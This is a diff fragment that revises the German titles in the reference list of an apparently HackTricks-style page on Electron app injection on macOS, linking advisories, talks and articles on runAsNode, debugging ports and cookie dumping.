-- [4] [Stellungnahme zu „runAsNode“-CVEs - Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
-- [5] [DEF CON 31 - ELECTRONizing macOS Privacy - Eine neue Waffe in deinem Red-Teaming-Arsenal - Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
+- [1] [Electron-Fuses](https://www.electronjs.org/docs/latest/tutorial/fuses)
+- [2] [macOS-Injection über Frameworks von Drittanbietern – TrustedSec](https://www.trustedsec.com/blog/macos-injection-via-third-party-frameworks)
+- [3] [Umgehung der ASAR-Integritätsprüfung durch Verwechslung des Dateityps (GHSA-7m48-wc93-9g85)](https://github.com/electron/electron/security/advisories/GHSA-7m48-wc93-9g85)
+- [4] [Stellungnahme zu „runAsNode“-CVEs – Electron](https://www.electronjs.org/blog/statement-run-as-node-cves)
+- [5] [DEF CON 31 – ELECTRONisierung des macOS-Datenschutzes – eine neue Waffe in deinem Red-Team-Arsenal – Wojciech Reguła](https://m.youtube.com/watch?v=VWQY5R2A6X8)
 - [6] [Umgebungsvariablen | Electron](https://www.electronjs.org/docs/latest/api/environment-variables#electron_run_as_node)
-- [7] [Warum Electron-Apps deine Geheimnisse nicht vertraulich speichern können: --inspect-Option](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
-- [8] [HackerOne-Bericht #1274695 - Electron-Debugging missbraucht, um beliebige Dateien herunterzuladen](https://hackerone.com/reports/1274695)
-- [9] [Die Hand im Cookie-Glas: Cookies mit Chromiums Remote-Debugger-Port auslesen - SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
-- [10] [Fehler beim Auslesen von Cookies mit Chromiums Remote-Debugger beheben - slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
+- [7] [Warum Electron-Apps deine Geheimnisse nicht vertraulich speichern können: die Option --inspect](https://medium.com/@metnew/why-electron-apps-cant-store-your-secrets-confidentially-inspect-option-a49950d6d51f)
+- [8] [HackerOne-Bericht Nr. 1274695 – Electron-Debugging zum Herunterladen beliebiger Dateien missbraucht](https://hackerone.com/reports/1274695)
+- [9] [Die Hand im Cookie-Glas: Cookies über den Remote-Debugger-Port von Chromium auslesen – SpecterOps](https://posts.specterops.io/hands-in-the-cookie-jar-dumping-cookies-with-chromiums-remote-debugger-port-34c4f468844e)
+- [10] [Fehler beim Auslesen von Cookies mit Chromiums Remote-Debugger beheben – slyd0g](https://slyd0g.medium.com/debugging-cookie-dumping-failures-with-chromiums-remote-debugger-8a4c4d19429f)
 
 {{#include ../../../banners/hacktricks-training.md}}
